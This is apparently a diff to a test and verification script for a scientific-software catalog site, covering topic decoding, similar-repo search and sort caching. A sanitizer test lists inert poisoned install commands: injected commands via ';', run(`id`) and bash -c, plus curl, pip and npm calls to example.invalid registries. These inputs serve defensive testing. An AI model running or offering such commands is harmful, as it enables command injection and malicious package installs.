@@ -27,7 +27,7 @@ async function importTsModule(relPath) {
 }
 
 const { fetchInitialCatalogData, hydrateCatalog } = await importTsModule('src/data/loadCatalog.ts');
-const { DEFAULT_FILTERS, exportReposAsCsv, filterAndSortRepos } = await importTsModule('src/data/searchEngine.ts');
+const { DEFAULT_FILTERS, exportReposAsCsv, filterAndSortRepos, findSimilarRepos } = await importTsModule('src/data/searchEngine.ts');
 const { getBilingualDescription } = await importTsModule('src/data/bilingualDesc.ts');
 const { fastHttpUrl, safeGitCloneUrl, safeHttpUrl, safeInstallCmd } = await importTsModule('src/data/safeUrl.ts');
 const { computeInsightsAnalytics, resolveInsightsAnalytics } = await importTsModule('src/data/insightsAnalytics.ts');
@@ -65,6 +65,42 @@ function fail(msg) {
   if (!r0 || r0.platformId !== 'github' || r0.isNonGithub !== false || !r0.url.startsWith('https://github.com/')) {
     fail('v1 18-column backward compatibility hydration failed');
   }
+}
+
+// 0a2. topicsVocab unit & regression checks (indexed rows, legacy raw string rows, out-of-bounds guards)
+{
+  const vocab = ['Python', 'Cheminformatics', 'RDKit'];
+  const baseRow = [
+    'org/topics-test', 'Sample desc', 42, 5, 0, 0, 3, '2025-01-01',
+    0, 0, 1, [], 1, [0, 1, 2], '', '', 0, 80, 0, '', '',
+  ];
+  const rawStringRow = [...baseRow];
+  rawStringRow[13] = ['Python', 'Cheminformatics', 'RDKit'];
+  const oobRow = [...baseRow];
+  oobRow[0] = 'org/topics-oob';
+  oobRow[13] = [-1, 0, 3, 999, 1.5, null, 'Fallback-Tag', 2];
+
+  const indexedCat = hydrateCatalog(meta, { v: 2, fields: raw.fields, topicsVocab: vocab, rows: [baseRow, oobRow] }, {});
+  const legacyCat = hydrateCatalog(meta, { v: 2, fields: raw.fields, rows: [rawStringRow] }, {});
+
+  const idxRec = indexedCat.repos[0];
+  const legRec = legacyCat.repos[0];
+  if (JSON.stringify(idxRec.topics) !== JSON.stringify(legRec.topics) || idxRec.topicsLower !== legRec.topicsLower) {
+    fail(`topicsVocab parity mismatch: indexed=${JSON.stringify(idxRec.topics)} vs legacy=${JSON.stringify(legRec.topics)}`);
+  }
+  const oobRec = indexedCat.repos[1];
+  if (JSON.stringify(oobRec.topics) !== JSON.stringify(['Python', 'Fallback-Tag', 'RDKit']) || oobRec.topicsLower !== 'python fallback-tag rdkit') {
+    fail(`topicsVocab out-of-bounds guard failed: got ${JSON.stringify(oobRec.topics)} (${oobRec.topicsLower})`);
+  }
+  if (!Array.isArray(raw.topicsVocab) || raw.topicsVocab.length === 0) {
+    fail('Regression: public/data/repos.json is missing non-empty topicsVocab');
+  } else {
+    const sampleWithTopics = raw.rows.find((row) => Array.isArray(row[13]) && row[13].length > 0);
+    if (!sampleWithTopics || typeof sampleWithTopics[13][0] !== 'number') {
+      fail('Regression: public/data/repos.json column 13 reverted to raw topic strings');
+    }
+  }
+  console.log('  [topicsVocab] Indexed decoding, legacy fallback, out-of-bounds guards, and regression check passed');
 }
 
 // 0b. Hydrate Stage 1 shard (repos_top.json) and measure parse + hydration latency
@@ -140,13 +176,16 @@ const hydrateMs = performance.now() - tHydrate0;
     if (requestedUrls.some((u) => u.endsWith('repos.json'))) {
       fail('Stage 1 fetchInitialCatalogData requested repos.json despite repos_top.json being available');
     }
+    if (requestedUrls.some((u) => u.endsWith('weekly_changelog.json') || u.endsWith('desc_zh.json'))) {
+      fail(`Stage 1 fetchInitialCatalogData must not block on weekly_changelog.json or desc_zh.json (got ${requestedUrls.join(', ')})`);
+    }
 
     const fallbackUrls = [];
-    const miniFull = { v: raw.v, fields: raw.fields, rows: raw.rows.slice(0, 50) };
+    const miniFull = { v: raw.v, fields: raw.fields, topicsVocab: raw.topicsVocab, rows: raw.rows.slice(0, 50) };
     globalThis.fetch = async (url) => {
       const s = String(url);
       fallbackUrls.push(s);
-      if (s.endsWith('meta.json')) return makeJsonResp(meta);
+      if (s.endsWith('meta.json')) return makeJsonResp({ ...meta, total_repos: miniFull.rows.length });
       if (s.endsWith('repos_top.json')) return { ok: false, status: 404, json: async () => null };
       if (s.endsWith('weekly_changelog.json')) return { ok: false, status: 404, json: async () => null };
       if (s.endsWith('desc_zh.json')) return makeJsonResp(descZhMap);
@@ -453,6 +492,15 @@ if (!safeOk || !safeLocal || !safeBadJs || !safeBadProtoRel || !safeBadAuth || !
     'git clone https://gitlab.example.org/org/repo.git;echo_INERT_MARKER_SEMI',
     'julia -e \'using Pkg; Pkg.add("Molly"); run(`id`)\'',
     'bash -c "echo evil"',
+    'pip install --index-url https://example.invalid/simple inert-pkg',
+    'pip install inert-pkg --extra-index-url https://example.invalid/simple',
+    'install.packages("inert", message("INERT_MARKER"))',
+    'BiocManager::install("inert", update = FALSE)',
+    'Pkg.add("inert"), println("INERT_MARKER")',
+    'gem install inert -s https://example.invalid',
+    'curl -O https://example.invalid/payload.sh',
+    'hf download org/repo --local-dir /tmp/evil',
+    'npm install --registry=https://example.invalid inert',
   ];
   for (const bad of poisonedCmds) {
     if (safeInstallCmd(bad) !== '') {
@@ -461,9 +509,15 @@ if (!safeOk || !safeLocal || !safeBadJs || !safeBadProtoRel || !safeBadAuth || !
   }
   const safeCmds = [
     'pip install pysam',
+    'pip install pysam --index-url https://pypi.org/simple',
     'conda install -c bioconda samtools',
+    'gem install bio -s https://gem.coop',
+    'hf download org/dataset --repo-type dataset',
+    'nextflow run nf-core/rnaseq -profile docker -r 3.14.0',
+    'shed-tools install --name fastqc --owner devteam',
     'install.packages("quanteda")',
     'BiocManager::install("DESeq2")',
+    'Pkg.add("Molly")',
     'git clone https://gitlab.cern.ch/lhcb/Moore.git',
     'julia -e \'using Pkg; Pkg.add("Molly")\'',
     'DOI: 10.1021/acs.jcim.3c00100',
@@ -682,6 +736,232 @@ if (!meta.insights || typeof meta.insights !== 'object') {
   ) {
     fail('meta.insights.lorenzPts diverged from fallback computation');
   }
+}
+
+// 16. findSimilarRepos posting-list & bounded top-K parity + edge cases
+{
+  const bruteForceSimilar = (cat, target, limit = 6) => {
+    if (!Number.isFinite(limit) || limit < 1) return [];
+    const cap = Math.floor(limit);
+    const targetSubSet = new Set(target.subIdxs);
+    const scored = [];
+    for (const r of cat.repos) {
+      if (r.id === target.id) continue;
+      let sim = 0;
+      if (r.primaryDomIdx === target.primaryDomIdx) sim += 3;
+      for (const s of r.subIdxs) {
+        if (targetSubSet.has(s)) sim += 4;
+      }
+      if (sim > 0) {
+        scored.push({ repo: r, sim: sim * 10 + Math.min(10, Math.log10(r.stars + 1) * 2) });
+      }
+    }
+    scored.sort((a, b) => b.sim - a.sim);
+    return scored.slice(0, cap).map((x) => x.repo);
+  };
+
+  // Sample 50 real catalog records for exact top-6 parity and warm latency check
+  const sampleCount = 50;
+  const step = Math.max(1, Math.floor(catalog.repos.length / sampleCount));
+  const sampleTargets = [];
+  for (let i = 0; i < catalog.repos.length && sampleTargets.length < sampleCount; i += step) {
+    sampleTargets.push(catalog.repos[i]);
+  }
+  findSimilarRepos(catalog, sampleTargets[0], 6);
+  const simTimes = [];
+  for (const target of sampleTargets) {
+    const t0 = performance.now();
+    const got = findSimilarRepos(catalog, target, 6);
+    simTimes.push(performance.now() - t0);
+    const exp = bruteForceSimilar(catalog, target, 6);
+    if (got.length !== exp.length || got.some((r, idx) => r.id !== exp[idx].id)) {
+      fail(`findSimilarRepos top-6 parity mismatch for repo id=${target.id} (${target.fullName})`);
+      break;
+    }
+  }
+  simTimes.sort((a, b) => a - b);
+  const warmMedian = simTimes[Math.floor(simTimes.length / 2)];
+  console.log(`  [findSimilarRepos] 50/50 top-6 parity verified, warm median=${warmMedian.toFixed(2)} ms`);
+
+  // Edge cases: limit <= 0, NaN, duplicate subIdxs, empty subIdxs, score=40 cross-posting-list tie, non-contiguous IDs
+  const baseRepo = catalog.repos[0];
+  if (
+    findSimilarRepos(catalog, baseRepo, 0).length !== 0 ||
+    findSimilarRepos(catalog, baseRepo, -2).length !== 0 ||
+    findSimilarRepos(catalog, baseRepo, Number.NaN).length !== 0
+  ) {
+    fail('findSimilarRepos did not return [] for limit <= 0 or NaN');
+  }
+
+  const mkSynth = (id, primaryDomIdx, subIdxs, stars) => ({
+    ...baseRepo,
+    id,
+    primaryDomIdx,
+    subIdxs,
+    stars,
+  });
+  const synthCatalog = {
+    ...catalog,
+    repos: [
+      mkSynth(500, 0, [], 150000), // idx 0, domain-only score=40
+      mkSynth(900, 1, [1], 0), // idx 1, subfield-only score=40
+      mkSynth(120, 0, [], 200000), // idx 2, domain-only score=40
+      mkSynth(777, 0, [1, 1, 999], 50), // idx 3, target (duplicate + missing sub)
+      mkSynth(888, 1, [], 10), // idx 4, empty subIdxs target
+    ],
+  };
+  for (const idx of [3, 4]) {
+    for (const lim of [1, 2, 6]) {
+      const got = findSimilarRepos(synthCatalog, synthCatalog.repos[idx], lim);
+      const exp = bruteForceSimilar(synthCatalog, synthCatalog.repos[idx], lim);
+      if (got.length !== exp.length || got.some((r, i) => r.id !== exp[i].id)) {
+        fail(`findSimilarRepos synthetic tie/edge-case mismatch (targetIdx=${idx}, limit=${lim})`);
+      }
+    }
+  }
+
+  // Preview-to-full catalog isolation
+  const s1Hits = findSimilarRepos(stage1Catalog, stage1Catalog.repos[0], 6);
+  const s1Exp = bruteForceSimilar(stage1Catalog, stage1Catalog.repos[0], 6);
+  if (s1Hits.length !== s1Exp.length || s1Hits.some((r, i) => r.id !== s1Exp[i].id)) {
+    fail('findSimilarRepos stage1Catalog parity failed');
+  }
+  const fullTarget = catalog.repos.find((r) => r.fullNameLower === stage1Catalog.repos[0].fullNameLower);
+  if (fullTarget) {
+    const fullHits = findSimilarRepos(catalog, fullTarget, 6);
+    const fullExp = bruteForceSimilar(catalog, fullTarget, 6);
+    if (fullHits.length !== fullExp.length || fullHits.some((r, i) => r.id !== fullExp[i].id)) {
+      fail('findSimilarRepos preview-to-full catalog isolation failed');
+    }
+  }
+}
+
+// 14. Lazy pre-sorted Int32Array cache parity, zero-sort regression, preview isolation & warm latency
+{
+  const nonQualityModes = ['stars', 'citations', 'pushed', 'rising', 'created', 'name'];
+  const refCompare = (a, b, mode) => {
+    if (mode === 'stars') {
+      const sa = a.metric === 'citations' ? -1 : a.stars;
+      const sb = b.metric === 'citations' ? -1 : b.stars;
+      return sb - sa || b.quality - a.quality;
+    }
+    if (mode === 'citations') {
+      const ca = a.metric === 'citations' ? a.stars : -1;
+      const cb = b.metric === 'citations' ? b.stars : -1;
+      return cb - ca || b.quality - a.quality;
+    }
+    if (mode === 'pushed') return a.pushedDays - b.pushedDays || b.stars - a.stars;
+    if (mode === 'rising') return b.starsDelta - a.starsDelta || a.pushedDays - b.pushedDays || b.stars - a.stars;
+    if (mode === 'created') return b.createdDateNum - a.createdDateNum || b.stars - a.stars;
+    if (mode === 'name') return a.fullNameLower < b.fullNameLower ? -1 : a.fullNameLower > b.fullNameLower ? 1 : 0;
+    return 0;
+  };
+
+  // Preview catalog must never pollute full catalog sort cache
+  const previewByName = filterAndSortRepos(stage1Catalog, { ...DEFAULT_FILTERS, sort: 'name' });
+  if (previewByName.length === 0 || previewByName.some((r) => r.id >= stage1Catalog.repos.length)) {
+    fail('Preview catalog non-quality sort returned invalid records');
+  }
+
+  // Narrow queries (M <= 1024) must not build full-catalog Int32Array index
+  {
+    const freshCatalog = { ...catalog };
+    const origTypedSort = Int32Array.prototype.sort;
+    let typedSortCalls = 0;
+    Int32Array.prototype.sort = function (...args) {
+      typedSortCalls++;
+      return origTypedSort.apply(this, args);
+    };
+    try {
+      const narrowHits = filterAndSortRepos(freshCatalog, { ...DEFAULT_FILTERS, q: 'rdkit', sort: 'name' });
+      if (narrowHits.length === 0 || narrowHits.length > 1024) {
+        fail(`Expected narrow query for sort-cache threshold test (got ${narrowHits.length})`);
+      }
+      if (typedSortCalls !== 0) {
+        fail(`Narrow query (M=${narrowHits.length}) unexpectedly triggered Int32Array.prototype.sort (${typedSortCalls}x)`);
+      }
+    } finally {
+      Int32Array.prototype.sort = origTypedSort;
+    }
+  }
+
+  const baseDefault = filterAndSortRepos(catalog, DEFAULT_FILTERS);
+  const baseAll = filterAndSortRepos(catalog, { ...DEFAULT_FILTERS, hideArchived: false });
+  const baseDomain = filterAndSortRepos(catalog, { ...DEFAULT_FILTERS, domain: meta.domains[0].id });
+
+  const sortSummary = [];
+  for (const mode of nonQualityModes) {
+    const warmDefault = filterAndSortRepos(catalog, { ...DEFAULT_FILTERS, sort: mode });
+
+    const expectedDefault = baseDefault.slice().sort((a, b) => refCompare(a, b, mode));
+    if (
+      warmDefault.length !== expectedDefault.length ||
+      warmDefault.some((r, idx) => r.id !== expectedDefault[idx].id)
+    ) {
+      fail(`Sort parity mismatch for DEFAULT_FILTERS sort="${mode}"`);
+    }
+
+    const warmAll = filterAndSortRepos(catalog, { ...DEFAULT_FILTERS, hideArchived: false, sort: mode });
+    const expectedAll = baseAll.slice().sort((a, b) => refCompare(a, b, mode));
+    if (warmAll.length !== expectedAll.length || warmAll.some((r, idx) => r.id !== expectedAll[idx].id)) {
+      fail(`Sort parity mismatch for hideArchived=false sort="${mode}"`);
+    }
+
+    const warmDomain = filterAndSortRepos(catalog, { ...DEFAULT_FILTERS, domain: meta.domains[0].id, sort: mode });
+    const expectedDomain = baseDomain.slice().sort((a, b) => refCompare(a, b, mode));
+    if (
+      warmDomain.length !== expectedDomain.length ||
+      warmDomain.some((r, idx) => r.id !== expectedDomain[idx].id)
+    ) {
+      fail(`Sort parity mismatch for domain=${meta.domains[0].id} sort="${mode}"`);
+    }
+
+    const origArrSort = Array.prototype.sort;
+    const origTypedSort = Int32Array.prototype.sort;
+    let arrSortCalls = 0;
+    let typedSortCalls = 0;
+    Array.prototype.sort = function (...args) {
+      arrSortCalls++;
+      return origArrSort.apply(this, args);
+    };
+    Int32Array.prototype.sort = function (...args) {
+      typedSortCalls++;
+      return origTypedSort.apply(this, args);
+    };
+    const samples = [];
+    try {
+      for (let iter = 0; iter < 5; iter++) {
+        const t0 = performance.now();
+        filterAndSortRepos(catalog, { ...DEFAULT_FILTERS, sort: mode });
+        samples.push(performance.now() - t0);
+      }
+    } finally {
+      Array.prototype.sort = origArrSort;
+      Int32Array.prototype.sort = origTypedSort;
+    }
+
+    if (arrSortCalls !== 0 || typedSortCalls !== 0) {
+      fail(
+        `Warm broad sort="${mode}" invoked sort (Array=${arrSortCalls}, Int32Array=${typedSortCalls}); expected 0`
+      );
+    }
+
+    samples.sort((a, b) => a - b);
+    const medianMs = samples[Math.floor(samples.length / 2)];
+    sortSummary.push(`${mode}=${medianMs.toFixed(2)}ms`);
+    if (medianMs >= 60) {
+      fail(`Warm sort="${mode}" median latency >= 60ms: ${medianMs.toFixed(2)} ms`);
+    }
+  }
+  console.log(`  [sort-cache] parity & 0-sort verified; warm medians: ${sortSummary.join(', ')}`);
+}
+
+// Lazy-loaded secondary views regression check
+try {
+  const { verifyLazyViews } = await import('./verify_lazy_views.mjs');
+  verifyLazyViews();
+} catch (err) {
+  fail(err instanceof Error ? err.message : String(err));
 }
 
 if (failures.length > 0) {
